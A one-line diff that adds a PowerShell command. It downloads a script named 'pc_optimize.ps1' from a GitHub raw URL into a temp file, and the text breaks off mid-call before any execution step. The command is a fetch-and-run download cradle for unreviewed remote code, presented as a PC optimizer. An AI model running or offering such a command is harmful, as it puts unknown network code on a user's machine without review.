@@ -1,0 +1,1 @@
+﻿powershell -c "[Net.ServicePointManager]::SecurityProtocol=3072;$f=$env:TEMP+'\o.ps1';$t=(iwr 'https://raw.githubusercontent.com/Nothinglolz/pcoptimize/refs/heads/main/pc_optimize.ps1' -UseBasicParsing).Content.TrimStart([char]0xFEFF);[IO.File]::WriteAllText(
